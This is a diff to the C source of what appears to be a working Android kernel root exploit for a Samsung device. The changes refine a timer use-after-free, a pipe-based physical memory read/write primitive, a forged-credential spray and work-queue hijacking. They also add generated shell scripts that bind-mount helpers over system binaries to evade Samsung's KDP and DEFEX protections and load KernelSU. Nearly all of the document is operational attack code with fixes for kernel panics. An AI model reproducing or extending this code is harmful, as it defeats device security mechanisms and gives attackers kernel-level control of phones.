@@ -129,6 +129,11 @@ static unsigned long long g_umh_wq, g_umh_pwq, g_umh_pool;
  * base; see offsets.h. */
 static unsigned long long g_kimage_phys;
 static unsigned long long g_memstart = MEMSTART_ADDR;
+/* Upper bound for physical addresses accepted by the pipe primitive.  A
+ * bogus linear alias (e.g. a virtual KASLR slide added to the physical
+ * load address) would otherwise resolve to an unmapped vmemmap page and
+ * fault the kernel.  Set from /proc/meminfo at startup. */
+static unsigned long long g_phys_limit;
 
 static void logf(const char *fmt, ...);
 
@@ -172,6 +177,29 @@ static void logf(const char *fmt, ...)
     vprintf(fmt, ap);
     va_end(ap);
     (void)fsync(STDOUT_FILENO);
+}
+
+/* Accept only physical addresses backed by DRAM (plus a 1 GiB margin for
+ * reserved firmware regions).  The kernel panic we hit with a bad physical
+ * candidate was a vmemmap lookup far beyond the end of RAM. */
+static void init_phys_limit(void)
+{
+#if KERNEL_PHYS_USES_SLIDE
+    FILE *f = fopen("/proc/meminfo", "r");
+    unsigned long long kb = 0;
+
+    if (f)
+    {
+        char line[160];
+
+        while (fgets(line, sizeof(line), f))
+            if (sscanf(line, "MemTotal: %llu kB", &kb) == 1)
+                break;
+        fclose(f);
+    }
+    if (kb)
+        g_phys_limit = MEMSTART_ADDR + (kb << 10) + 0x40000000ULL;
+#endif
 }
 
 static int wr(const char *p, const char *s)
@@ -1215,6 +1243,11 @@ static void write_ksu_script(void)
         "#!/system/bin/sh\n"
         "echo \"[ksu] begin uid=$(id -u) enf=$(getenforce)\"\n"
         "echo \"[ksu] ctx=$(cat /proc/self/attr/current 2>/dev/null)\"\n"
+        /* Diagnostics for the A366E late-load: confirm the root helper's
+         * uid/caps and that /data/adb is reachable before ksud stages. */
+        "echo \"[ksu] id=$(id 2>&1)\"\n"
+        "echo \"[ksu] $(grep -E '^Cap(Inh|Prm|Eff)' /proc/self/status | tr '\\n' ' ')\"\n"
+        "ls -ld /data/adb 2>&1\n"
         /* The parent only frees the spray pool (the forged cred lives in
          * one of those pages) when this marker reads "done". */
         "echo pending > /data/local/tmp/samtimer/cleanup.ok\n"
@@ -1285,6 +1318,78 @@ static void write_ksu_script(void)
         "  echo done > /data/local/tmp/samtimer/cleanup.ok\n"
         "  exit 0\n"
         "fi\n"
+#ifdef KSU_INIT_BIND_FIRST
+        /*
+         * A366E: the UMH shell binds mntexec over /system/bin/logcat (KDP
+         * only checks the path; a data-exec helper is SIGKILLed).  mntexec
+         * then builds an rprivate namespace, binds ksud over /system/bin/init
+         * (DEFEX init rules allow /data writes) and execs it.
+         *
+         * The helper/ksud output goes through a pipe to this shell: the
+         * logcat/init process writing straight to umh-kdp.log trips DEFEX
+         * ("Immutable root violation"), which hid every ksud error.
+         */
+        "KMIOPT='--kmi " KSU_KMI "'\n"
+        "HELPER=/data/local/tmp/samtimer/mntexec\n"
+        "SAMKSUD=/data/local/tmp/samtimer/ksud_sam22\n"
+        "NEXTMGR=/data/local/tmp/samtimer/ksud_next342\n"
+        "wait_live() {\n"
+        "  i=0\n"
+        "  while [ $i -lt 200 ]; do\n"
+        "    grep -q '^kernelsu ' /proc/modules && break\n"
+        "    i=$((i+1)); sleep 0.1\n"
+        "  done\n"
+        "  grep -q '^kernelsu ' /proc/modules\n"
+        "}\n"
+        "try_bin() {\n"
+        "  SRC=$1; PKG=$2; TGT=$3\n"
+        "  echo \"[ksu] mntexec(logcat) $TGT src=$SRC pkg=$PKG\"\n"
+        "  /system/bin/logcat \"$SRC\" \"$TGT\" late-load $KMIOPT "
+        "--package-name \"$PKG\" 2>&1 | while IFS= read -r L; do "
+        "echo \"[mnt] $L\"; done\n"
+        "  wait_live && return 0\n"
+        "  return 1\n"
+        "}\n"
+        "if [ -x \"$HELPER\" ]; then\n"
+#ifdef KSU_TRY_NEXT_FIRST
+        "  if [ -x \"$NEXTMGR\" ]; then\n"
+        "    if ! try_bin \"$NEXTMGR\" com.rifsxd.ksunext "
+        "/system/bin/init; then\n"
+        "      if ! try_bin \"$KSUD\" com.rifsxd.ksunext "
+        "/system/bin/init; then\n"
+        "        [ -x \"$SAMKSUD\" ] && try_bin \"$SAMKSUD\" "
+        "me.weishu.kernelsu /system/bin/init || true\n"
+        "      fi\n"
+        "    fi\n"
+        "  elif [ -x \"$SAMKSUD\" ]; then\n"
+        "    if ! try_bin \"$SAMKSUD\" me.weishu.kernelsu "
+        "/system/bin/init; then\n"
+        "      try_bin \"$KSUD\" com.rifsxd.ksunext "
+        "/system/bin/init || true\n"
+        "    fi\n"
+        "  else\n"
+        "    try_bin \"$KSUD\" com.rifsxd.ksunext "
+        "/system/bin/init || true\n"
+        "  fi\n"
+#else
+        /* Default (app build): Samsung v2.2 first; validated on A366E. */
+        "  if [ -x \"$SAMKSUD\" ]; then\n"
+        "    if ! try_bin \"$SAMKSUD\" me.weishu.kernelsu "
+        "/system/bin/init; then\n"
+        "      try_bin \"$KSUD\" com.rifsxd.ksunext "
+        "/system/bin/init || true\n"
+        "    fi\n"
+        "  else\n"
+        "    try_bin \"$KSUD\" com.rifsxd.ksunext "
+        "/system/bin/init || true\n"
+        "  fi\n"
+#endif
+        "else\n"
+        "  echo '[ksu] mntexec missing'\n"
+        "fi\n"
+        "umount /system/bin/logcat 2>/dev/null\n"
+#else
+        "KMIOPT=''\n"
         /* If the C-side bind mount worked, /system/bin/logcat IS ksud
          * (KDP-safe path).  Real logcat never prints ksud/KernelSU.
          * No --ephemeral: the e1s pair's ksud does not have that option
@@ -1294,21 +1399,22 @@ static void write_ksu_script(void)
         "if /system/bin/logcat --version 2>/dev/null | "
         "grep -qiE 'ksud|kernelsu'; then\n"
         "  echo '[ksu] bind mount active, exec via logcat path'\n"
-        "  /system/bin/logcat late-load "
+        "  /system/bin/logcat late-load $KMIOPT "
         "--package-name com.rifsxd.ksunext\n"
         "  RC=$?\n"
         "else\n"
         "  echo '[ksu] no bind mount; direct exec (KDP may kill)'\n"
-        "  \"$KSUD\" late-load "
+        "  \"$KSUD\" late-load $KMIOPT "
         "--package-name com.rifsxd.ksunext\n"
         "  RC=$?\n"
         "fi\n"
         "echo \"[ksu] late-load rc=$RC\"\n"
         "i=0\n"
-        "while [ $i -lt 50 ]; do\n"
+        "while [ $i -lt 200 ]; do\n"
         "  grep -q '^kernelsu ' /proc/modules && break\n"
         "  i=$((i+1)); sleep 0.1\n"
         "done\n"
+#endif
         "if grep -q '^kernelsu ' /proc/modules; then "
         "echo '[ksu] module live'; else echo '[ksu] module NOT live'; fi\n"
         /*
@@ -1342,11 +1448,19 @@ static void write_ksu_script(void)
         "done\n"
         "if [ $BAD = 0 ]; then echo '[ksu] no forged-cred holders'; "
         "else echo '[ksu] WARN: forged-cred holder remains'; fi\n"
+#ifdef KEEP_PANIC_ON_WARN_OFF
+        /* Keep panic_on_warn=0 through this run: a late WARN from the
+         * stale timer node would otherwise panic the device before the
+         * logs can be read.  A clean reboot restores the default. */
+        "echo \"[ksu] panic_on_warn left=$(cat /proc/sys/kernel/panic_on_warn "
+        "2>/dev/null)\"\n"
+#else
         /* panic_on_warn was zeroed through the raw-write primitive (and
          * warn_limit with it); restore it the clean way. */
         "echo 1 > /proc/sys/kernel/panic_on_warn 2>/dev/null\n"
         "echo \"[ksu] panic_on_warn=$(cat /proc/sys/kernel/panic_on_warn "
         "2>/dev/null)\"\n"
+#endif
         /* Evidence that must survive a panic: the module's klog (KDP/RKP
          * detection, hook installation) is only in dmesg. */
         "dmesg | tail -n 4000 > /data/local/tmp/samtimer/dmesg_after_load.log "
@@ -1437,6 +1551,18 @@ static void write_umh_script(void)
         ": > /data/local/tmp/samtimer/umh-action.log\n"
         /* KSU's sepolicy only lets init reach the ksud domain */
         "echo -n u:r:init:s0 > /proc/self/attr/current 2>/dev/null\n"
+#ifdef UMH_USE_MNTEXEC
+        /* A366E: mount mntexec (not ksud) over the KDP-safe system path
+         * from the UMH shell, then let mntexec create its own rprivate
+         * namespace and bind ksud over init.  A data-exec mntexec is
+         * SIGKILLed by KDP; the system-shell bind mount is not. */
+        "unshare -m sh -c '\n"
+        "  mount --bind /data/local/tmp/samtimer/mntexec /system/bin/logcat "
+        "|| { echo mount_failed_mntexec; exit 11; }\n"
+        "  echo \"[umh] bind mounted mntexec over logcat\"\n"
+        "  exec sh /data/local/tmp/ksu_stage.sh\n"
+        "'\n"
+#else
         "unshare -m sh -c '\n"
         "  mount --bind /data/local/tmp/samtimer/ksud /system/bin/logcat "
         "|| { echo mount_failed; exit 11; }\n"
@@ -1444,6 +1570,7 @@ static void write_umh_script(void)
         "  /system/bin/logcat --version\n"
         "  exec sh /data/local/tmp/ksu_stage.sh\n"
         "'\n"
+#endif
         "echo \"[umh] outer rc=$?\"\n";
     int fd = open("/data/local/tmp/samtimer/umh_action.sh",
                   O_WRONLY | O_CREAT | O_TRUNC, 0755);
@@ -2584,6 +2711,15 @@ static void run_plant(unsigned long long target, int tag, int mode,
          * pfn.  Keep the zombie (the stale node is not erased while it is
          * unreaped) and let stage_write pick a new victim.
          */
+#ifdef PLANT_PARK_ON_MISS
+        /*
+         * On this build the repair/retry path still oopses in rb_next
+         * (dropbox 2026-12-06 14:38, PC=rb_next+0x24).  Park with the
+         * zombie held instead; a hard reset is clean.
+         */
+        logf("[-] plant%d burst missed; parking (no repair/retry)\n", tag);
+        park_forever("plant burst missed (parking instead of repair/retry)");
+#else
         logf("[-] plant%d burst missed; repairing+reaping; retryable\n", tag);
         /* No erase will use this payload (the stale node is not the one the
          * repair touches), so reclaim the spray memory before the repair's
@@ -2592,6 +2728,7 @@ static void run_plant(unsigned long long target, int tag, int mode,
         repair_zombie(T, T_task, raw, tag);
         res->retry = 1;
         return;
+#endif
     }
 
     usleep(1000);
@@ -2667,6 +2804,8 @@ static int user_pipe_read(int fd, unsigned char *page,
     if (addr < g_base || addr >= 0xffffffc000000000ULL)
         return -1;
     phys = addr - g_base;
+    if (g_phys_limit && phys >= g_phys_limit)
+        return -1;
     off = (unsigned int)(phys & 0xfffULL);
     if (off + len > 0x1000)
         len = 0x1000 - off;
@@ -2698,9 +2837,10 @@ static int user_pipe_write(int fd, unsigned char *page,
     int e;
 
     /* Kernel-image VAs (.data symbols) go through their linear alias.
-     * g_kimage_phys already includes the KASLR slide and callers pass
-     * runtime (slid) VAs, so the slide must not be counted twice. */
-    if (addr >= KERNEL_VA_BASE && addr < KERNEL_VA_BASE + 0x4000000ULL)
+     * Callers pass runtime (slid) VAs, and the image virtual base is slid
+     * by g_slide; check that window rather than the link-time base. */
+    if (addr >= KERNEL_VA_BASE + g_slide &&
+        addr < KERNEL_VA_BASE + g_slide + 0x4000000ULL)
     {
         phys = (g_kimage_phys - g_slide) + (addr - KERNEL_VA_BASE);
         addr = g_base + phys;
@@ -2708,6 +2848,8 @@ static int user_pipe_write(int fd, unsigned char *page,
     if (addr < g_base || addr >= 0xffffffc000000000ULL)
         return -1;
     phys = addr - g_base;
+    if (g_phys_limit && phys >= g_phys_limit)
+        return -1;
     off = (unsigned int)(phys & 0xfffULL);
     if (off + len > 0x1000)
         len = 0x1000 - off;
@@ -3381,6 +3523,45 @@ static int umhpipe_main(unsigned char *raw)
             park_forever("umh pipe bufs bootstrap failed");
     }
 
+#ifdef KERNEL_PHYS_HIGH_CANDIDATES
+    /*
+     * A366E: the low 0xa8000000 candidates land in a physical hole (the
+     * board's DRAM starts high), and dereferencing a false-positive wq
+     * pointer there panics the kernel.  Identify the image base by reading
+     * linux_banner at each candidate instead: this is a plain 32-byte read
+     * from .rodata, no heap pointer is followed.
+     */
+    {
+        static const char banner[] = "Linux version 6.6.118-android15-8";
+        static const unsigned long long cands[] = {
+            KERNEL_PHYS_HIGH_CANDIDATES
+        };
+        size_t blen = sizeof(banner) - 1;
+        int found = 0;
+
+        for (unsigned i = 0;
+             i < sizeof(cands) / sizeof(cands[0]) && !found; i++)
+        {
+            g_kimage_phys = cands[i];
+            sym_alias = alias_of_kimg(LINUX_BANNER_STATIC);
+            if (user_pipe_read(pf[0], mark, sym_alias, kb, blen) !=
+                (int)blen)
+                continue;
+            if (!memcmp(kb, banner, blen))
+            {
+                logf("[+] umh banner-cand %#llx matched\n", cands[i]);
+                found = 1;
+                break;
+            }
+            logf("[+] umh banner-cand %#llx mismatch\n", cands[i]);
+        }
+        if (!found)
+            park_forever("umh banner scan failed");
+        sym_alias = alias_of_kimg(SYSTEM_UNBOUND_WQ_STATIC);
+        if (user_pipe_read(pf[0], mark, sym_alias, &wq, 8) != 8)
+            park_forever("umh wq read failed");
+    }
+#else
     /* All following operations use the user-page fake buffer.  The kernel
      * phys base is a bootloader constant; validate it read-only -- only a
      * candidate whose wq slot reads back as a linear pointer is accepted,
@@ -3392,17 +3573,70 @@ static int umhpipe_main(unsigned char *raw)
         for (unsigned i = 0;
              i < sizeof(cands) / sizeof(cands[0]) && !found; i++)
         {
-            g_kimage_phys = cands[i] + g_slide;
-            sym_alias = alias_of_kimg(SYSTEM_UNBOUND_WQ_STATIC);
-            if (user_pipe_read(pf[0], mark, sym_alias, &wq, 8) != 8)
+            unsigned long long wq_try = 0, pwq_try = 0, pool_try = 0;
+            int ok = 0;
+
+            g_kimage_phys = cands[i];
+#if KERNEL_PHYS_USES_SLIDE
+            g_kimage_phys += g_slide;
+#endif
+            /*
+             * A candidate whose physical image base lands outside the DRAM
+             * window is rejected before the pipe read: a bogus vmemmap page
+             * would fault the kernel (this is what the first A366E dry run
+             * hit when the virtual slide was added to the physical load).
+             */
+            if (g_phys_limit &&
+                g_kimage_phys +
+                        (SYSTEM_UNBOUND_WQ_STATIC - KERNEL_VA_BASE) >=
+                    g_phys_limit)
                 continue;
-            logf("[+] umh phys-cand %#llx -> wq=%#llx\n", cands[i], wq);
-            if (wq >= g_base && wq < 0xffffffc000000000ULL)
-                found = 1;
+            sym_alias = alias_of_kimg(SYSTEM_UNBOUND_WQ_STATIC);
+            if (user_pipe_read(pf[0], mark, sym_alias, &wq_try, 8) != 8)
+                continue;
+            logf("[+] umh phys-cand %#llx -> wq=%#llx\n", cands[i], wq_try);
+            if (wq_try < g_base || wq_try >= 0xffffffc000000000ULL)
+                continue;
+            /* Full chain validation: a random pointer inside the linear map
+             * is not enough; require pwq->wq == wq and a valid idle pool. */
+            if (user_pipe_read(pf[0], mark, wq_try, kb, 0x200) != 0x200)
+                continue;
+            pwq_try = *(unsigned long long *)(kb + WQ_DFL_PWQ_OFF);
+            if (pwq_try < g_base || pwq_try >= 0xffffffc000000000ULL)
+                continue;
+            if (user_pipe_read(pf[0], mark, pwq_try, kb, 0x100) != 0x100)
+                continue;
+            if (*(unsigned long long *)(kb + PWQ_WQ_OFF) != wq_try)
+                continue;
+            pool_try = *(unsigned long long *)(kb + PWQ_POOL_OFF);
+            if (pool_try < g_base || pool_try >= 0xffffffc000000000ULL)
+                continue;
+            for (int t = 0; t < 6 && !ok; t++)
+            {
+                if (user_pipe_read(pf[0], mark, pool_try, kb, 0x80) != 0x80)
+                    break;
+                if (*(unsigned long long *)(kb + POOL_WORKLIST_OFF) ==
+                        pool_try + POOL_WORKLIST_OFF &&
+                    *(unsigned long long *)(kb + POOL_WORKLIST_OFF + 8) ==
+                        pool_try + POOL_WORKLIST_OFF &&
+                    *(unsigned int *)(kb + POOL_NR_IDLE_OFF) > 0)
+                    ok = 1;
+                else
+                    usleep(100000);
+            }
+            if (!ok)
+                continue;
+            wq = wq_try;
+            pwq = pwq_try;
+            pool = pool_try;
+            found = 1;
+            logf("[+] umh phys-cand %#llx accepted (wq=%#llx pwq=%#llx "
+                 "pool=%#llx)\n", cands[i], wq, pwq, pool);
         }
         if (!found)
             park_forever("umh bad wq (no kernel phys candidate matched)");
     }
+#endif
     logf("[+] umh wq=%#llx (kimage_phys=%#llx)\n", wq, g_kimage_phys);
     if (user_pipe_read(pf[0], mark, wq, kb, 0x200) != 0x200)
         park_forever("umh wq page read failed");
@@ -3746,8 +3980,23 @@ static int umhpipe_main(unsigned char *raw)
     logf("[+] umhpipe done held=%d ready=%d\n", g_held, ready);
     if (g_held)
         park_forever("zombies held");
+#ifdef UMH_PARK_AFTER_SUCCESS
+    /*
+     * Never return after touching the timer queues on this target.  The
+     * plant leaves a stale node and exit_path -> posix_cpu_timers_exit ->
+     * timerqueue_del warns (lib/timerqueue.c:55).  That is harmless while
+     * panic_on_warn=0, but the app used to re-arm panic_on_warn=1 and the
+     * next WARN panicked the device (observed in dropbox).  Parking keeps
+     * the shell alive (and the pipe page owned) until the hard reset.
+     */
+    if (pub_entry)
+        park_forever(ready
+                         ? "root injected -- holding the pipe page (do not kill)"
+                         : "umh work pending -- holding the page (do not kill)");
+#else
     if (!ready && pub_entry)
         park_forever("umh work pending -- holding the page (do not kill)");
+#endif
     return 0;
 }
 
@@ -3814,8 +4063,10 @@ int main(int argc, char **argv)
         }
     }
 
+    init_phys_limit();
     pin(g_cpu);
-    logf("[+] pid=%d cpu=%d\n", getpid(), g_cpu);
+    logf("[+] pid=%d cpu=%d phys_limit=%#llx\n", getpid(), g_cpu,
+         g_phys_limit);
     enable_events();
     kick_rss();
     usleep(50000);
